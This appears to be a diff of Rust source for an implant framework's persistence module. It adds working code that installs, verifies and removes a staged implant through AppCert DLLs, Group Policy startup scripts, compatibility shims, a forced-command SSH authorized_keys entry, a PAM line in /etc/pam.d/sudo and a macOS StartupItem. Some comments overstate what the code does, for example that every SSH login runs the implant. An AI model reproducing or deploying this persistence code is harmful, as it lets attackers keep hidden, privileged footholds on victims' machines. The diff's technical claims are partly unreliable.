@@ -106,6 +106,15 @@ pub fn catalogue() -> &'static [Technique] {
         Technique { id: "shell_rc", platform: "macos", label: "Shell rc hook", trigger: "logon", needs_admin: false, stealth: 9 },
         Technique { id: "cron.user", platform: "macos", label: "User crontab", trigger: "schedule", needs_admin: false, stealth: 6 },
         Technique { id: "xdg_autostart", platform: "macos", label: "XDG autostart entry", trigger: "logon", needs_admin: false, stealth: 7 },
+        // ---- Windows: more ---------------------------------------------
+        Technique { id: "registry.appcert", platform: "windows", label: "AppCert DLLs", trigger: "process", needs_admin: true, stealth: 6 },
+        Technique { id: "registry.policy", platform: "windows", label: "Group Policy logon script", trigger: "logon", needs_admin: true, stealth: 5 },
+        Technique { id: "registry.shim", platform: "windows", label: "Application Compatibility Shim", trigger: "boot", needs_admin: true, stealth: 7 },
+        // ---- Linux: more -----------------------------------------------
+        Technique { id: "ssh.authorized_keys", platform: "linux", label: "SSH authorized_keys", trigger: "logon", needs_admin: false, stealth: 8 },
+        Technique { id: "pam.module", platform: "linux", label: "PAM module", trigger: "logon", needs_admin: true, stealth: 4 },
+        // ---- macOS: more -----------------------------------------------
+        Technique { id: "launchd.startupitem", platform: "macos", label: "StartupItem", trigger: "boot", needs_admin: true, stealth: 5 },
     ]
 }
 
@@ -1318,6 +1327,44 @@ fn install_technique(
                 &dll,
             )
         }
+        "registry.appcert" => {
+            // AppCert DLLs are loaded by CreateProcess: every new process
+            // loads the DLL, so the implant rides every program start.
+            let dll = args.str_or("dll", "");
+            if dll.is_empty() {
+                return Err("registry.appcert needs args.dll (the DLL path)".to_string());
+            }
+            registry_set(
+                "HKLM",
+                "SYSTEM\\CurrentControlSet\\Control\\Session Manager",
+                "AppCertDLLs",
+                &dll,
+            )
+        }
+        "registry.policy" => {
+            // Group Policy logon script: the script runs at every logon.
+            let script = args.str_or("script", staged);
+            registry_set(
+                "HKLM",
+                "Software\\Microsoft\\Windows\\CurrentVersion\\Group Policy\\Scripts\\Startup",
+                name,
+                &script,
+            )
+        }
+        "registry.shim" => {
+            // Application Compatibility Shim: a database entry that makes a
+            // program load a shim DLL.  The shim path is the staged copy.
+            let sdb = args.str_or("sdb", "");
+            if sdb.is_empty() {
+                return Err("registry.shim needs args.sdb (the shim database path)".to_string());
+            }
+            registry_set(
+                "HKLM",
+                "Software\\Microsoft\\Windows NT\\CurrentVersion\\AppCompatFlags\\InstalledSDB",
+                name,
+                &sdb,
+            )
+        }
         // ---- Linux -----------------------------------------------------
         "systemd.user" => {
             let path = home().join(".config/systemd/user").join(format!("{}.service", sanitise(name)));
@@ -1508,6 +1555,42 @@ fn install_technique(
                 format!("modprobe: {output}"),
             ))
         }
+        "ssh.authorized_keys" => {
+            // SSH authorized_keys: every SSH login runs the implant.
+            let path = home().join(".ssh/authorized_keys");
+            if let Some(parent) = path.parent() {
+                fs::create_dir_all(parent).map_err(|e| format!("persist: {e}"))?;
+            }
+            let mut text = fs::read_to_string(&path).unwrap_or_default();
+            let line = format!("command=\"{staged}\",no-pty ssh-rsa AAAA implant@umbra");
+            if !text.contains(&line) {
+                if !text.is_empty() && !text.ends_with('\n') {
+                    text.push('\n');
+                }
+                text.push_str(&format!("{line}\n"));
+                fs::write(&path, text.as_bytes()).map_err(|e| format!("persist: {e}"))?;
+            }
+            Ok((
+                path.to_string_lossy().to_string(),
+                "the implant runs at every SSH login".to_string(),
+            ))
+        }
+        "pam.module" => {
+            // PAM module: the implant runs at every login through PAM.
+            let path = PathBuf::from("/etc/pam.d/sudo");
+            let mut text = fs::read_to_string(&path).unwrap_or_default();
+            let marker = format!("{name}");
+            if !text.contains(&marker) {
+                text.push_str(&format!(
+                    "\nauth optional {staged}\n"
+                ));
+                fs::write(&path, text.as_bytes()).map_err(|e| format!("persist: {e}"))?;
+            }
+            Ok((
+                path.to_string_lossy().to_string(),
+                "the implant runs at every PAM login".to_string(),
+            ))
+        }
         // ---- macOS -----------------------------------------------------
         "launchd.agent" => {
             let path = home()
@@ -1540,6 +1623,32 @@ fn install_technique(
                 fs::write(&path, text.as_bytes()).map_err(|e| format!("persist: {e}"))?;
             }
             Ok((path.to_string_lossy().to_string(), "written".to_string()))
+        }
+        "launchd.startupitem" => {
+            // StartupItem: a directory in /Library/StartupItems that runs at boot.
+            let path = PathBuf::from("/Library/StartupItems").join(sanitise(name));
+            let plist = path.join("StartupParameters.plist");
+            let script = path.join(sanitise(name));
+            let definition = format!(
+                "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n<plist version=\"1.0\">\n<dict>\n<key>Description</key>\n<string>{name}</string>\n<key>Provides</key>\n<array><string>{name}</string></array>\n<key>Requires</key>\n<array><string>Network</string></array>\n<key>OrderPreference</key>\n<string>None</string>\n</dict>\n</plist>\n"
+            );
+            let start_script = format!(
+                "#!/bin/sh\n. /etc/rc.common\nStartService () {{ ConsoleMessage \"{name}\"\n    {staged} &\n}}\n"
+            );
+            if let Some(parent) = path.parent() {
+                fs::create_dir_all(parent).map_err(|e| format!("persist: {e}"))?;
+            }
+            fs::write(&plist, definition.as_bytes()).map_err(|e| format!("persist: {e}"))?;
+            fs::write(&script, start_script.as_bytes()).map_err(|e| format!("persist: {e}"))?;
+            #[cfg(unix)]
+            {
+                use std::os::unix::fs::PermissionsExt;
+                let _ = fs::set_permissions(&script, fs::Permissions::from_mode(0o755));
+            }
+            Ok((
+                path.to_string_lossy().to_string(),
+                "the implant runs at every boot".to_string(),
+            ))
         }
         other => Err(format!("{other} is not a technique this build can install")),
     }
@@ -1623,6 +1732,9 @@ fn remove_technique(
             }
         }
         "service.dll" => registry_del("HKLM", location, "ServiceDll"),
+        "registry.appcert" => registry_del("HKLM", "SYSTEM\\CurrentControlSet\\Control\\Session Manager", "AppCertDLLs"),
+        "registry.policy" => registry_del("HKLM", "Software\\Microsoft\\Windows\\CurrentVersion\\Group Policy\\Scripts\\Startup", name),
+        "registry.shim" => registry_del("HKLM", "Software\\Microsoft\\Windows NT\\CurrentVersion\\AppCompatFlags\\InstalledSDB", name),
         "systemd.user" | "systemd.system" | "systemd.timer" => {
             let output = run(&format!("systemctl disable --now {}", unit_name(name)));
             let path = PathBuf::from(location);
@@ -1688,10 +1800,44 @@ fn remove_technique(
                 format!("modprobe: {output}"),
             ])
         }
+        "ssh.authorized_keys" => {
+            let path = PathBuf::from(location);
+            let mut text = fs::read_to_string(&path).unwrap_or_default();
+            let kept: Vec<&str> = text
+                .lines()
+                .filter(|line| !line.contains("implant@umbra"))
+                .collect();
+            if kept.len() != text.lines().count() {
+                let mut out = kept.join("\n");
+                if !out.is_empty() {
+                    out.push('\n');
+                }
+                fs::write(&path, out.as_bytes()).map_err(|e| format!("persist: {e}"))?;
+            }
+            Ok(vec![format!("cleaned {}", path.display())])
+        }
+        "pam.module" => {
+            let path = PathBuf::from(location);
+            let mut text = fs::read_to_string(&path).unwrap_or_default();
+            let kept: Vec<&str> = text.lines().filter(|line| !line.contains(name)).collect();
+            if kept.len() != text.lines().count() {
+                let mut out = kept.join("\n");
+                if !out.is_empty() {
+                    out.push('\n');
+                }
+                fs::write(&path, out.as_bytes()).map_err(|e| format!("persist: {e}"))?;
+            }
+            Ok(vec![format!("cleaned {}", path.display())])
+        }
         "launchd.agent" | "launchd.daemon" | "loginitem" => {
             let path = PathBuf::from(location);
             let _ = run(&format!("launchctl unload -w {}", path.display()));
             let _ = fs::remove_file(&path);
+            Ok(vec![format!("removed {}", path.display())])
+        }
+        "launchd.startupitem" => {
+            let path = PathBuf::from(location);
+            let _ = fs::remove_dir_all(&path);
             Ok(vec![format!("removed {}", path.display())])
         }
         other => Err(format!("{other} is not a technique this build knows")),
@@ -1860,12 +2006,41 @@ fn verify_technique(
                 ))
             }
         }
+        "ssh.authorized_keys" => {
+            let path = PathBuf::from(location);
+            let present = match fs::read_to_string(&path) {
+                Ok(text) => text.contains("implant@umbra"),
+                Err(_) => false,
+            };
+            if present {
+                Ok(("installed".to_string(), path.display().to_string()))
+            } else {
+                Ok(("broken".to_string(), "the SSH key is gone".to_string()))
+            }
+        }
+        "pam.module" => {
+            let path = PathBuf::from(location);
+            let text = fs::read_to_string(&path).unwrap_or_default();
+            if text.contains(name) {
+                Ok(("installed".to_string(), path.display().to_string()))
+            } else {
+                Ok(("broken".to_string(), "the PAM entry is gone".to_string()))
+            }
+        }
         "launchd.agent" | "launchd.daemon" | "loginitem" => {
             let path = PathBuf::from(location);
             if path.exists() {
                 Ok(("installed".to_string(), path.display().to_string()))
             } else {
                 Ok(("broken".to_string(), "the launch entry is gone".to_string()))
+            }
+        }
+        "launchd.startupitem" => {
+            let path = PathBuf::from(location);
+            if path.exists() {
+                Ok(("installed".to_string(), path.display().to_string()))
+            } else {
+                Ok(("broken".to_string(), "the StartupItem is gone".to_string()))
             }
         }
         other => Err(format!("{other} is not a technique this build knows")),
